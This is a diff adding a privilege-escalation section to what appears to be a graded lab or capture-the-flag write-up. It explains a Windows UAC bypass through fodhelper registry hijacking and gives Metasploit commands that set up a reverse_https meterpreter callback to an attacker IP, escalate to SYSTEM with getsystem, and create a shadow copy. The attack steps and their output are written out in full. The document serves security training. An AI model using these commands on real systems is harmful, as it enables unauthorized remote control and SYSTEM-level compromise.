@@ -298,3 +298,53 @@ sudo python3 /tmp/extract_smtp.py
 ```
 
 ![Extract script run](extraction.png)
+
+## 6. Phase 4 — Local Privilege Escalation (15 pts)
+
+### 6.1 Vulnerability Identified
+
+**Name / CVE:** UAC Bypass via Fodhelper; design flaw
+
+**Root Cause:** A lack of registry validation and auto-elevation inheritance within the Windows Feature of `fodhelper.exe` allows us to bypass UAC through registry hijacking and trusted process spoofing. Because it is a default administrative binary in Windows and signed by Microsoft, it auto-elevates without displaying a UAC prompt.
+
+**How It Bypasses Standard Controls:** When a user account belonging to the local Administrators group runs under a medium-integrity split token, UAC normally restricts privileged actions. By writing a custom execution payload into `HKCU\Software\Classes\ms-settings\Shell\Open\command` and invoking `fodhelper.exe`, the auto-elevating executable reads and executes the custom registry value under a High Integrity token, bypassing the UAC interaction prompt.
+
+Once a session has been established with the first `reverse_https` payload, run these commands via msf to exploit the weakness:
+
+```bash
+use exploit/windows/local/bypassuac_fodhelper
+set SESSION 1
+set PAYLOAD windows/meterpreter/reverse_https
+set LHOST 10.0.17.44
+set LPORT 12003
+exploit
+
+meterpreter > getuid
+meterpreter > getsystem
+meterpreter > getuid
+```
+
+**Link to Phase 2 Enumeration:** Using `getprivs` to identify that champuser belongs to the `BUILTIN\Administrators` group was key. If the account were only an unprivileged user without local admin group membership, the UAC bypass vectors would not work.
+
+### 6.2 Exploitation
+
+```bash
+msf exploit(windows/local/bypassuac_fodhelper) > sessions -i 2
+[*] Starting interaction with 2 ...
+
+meterpreter > getsystem
+... got system via technique 1 (Named Pipe Impersonation (In Memory/Admin)).
+meterpreter > getuid
+Server username: NT AUTHORITY\SYSTEM
+```
+
+### 6.3 C2-Side Verification (vssadmin)
+
+```bash
+shell
+wmic shadowcopy call create Volume="C:\"
+
+vssadmin list shadows
+```
+
+[SCREENSHOT: output confirming shadow copy exists via the SYSTEM-level session]
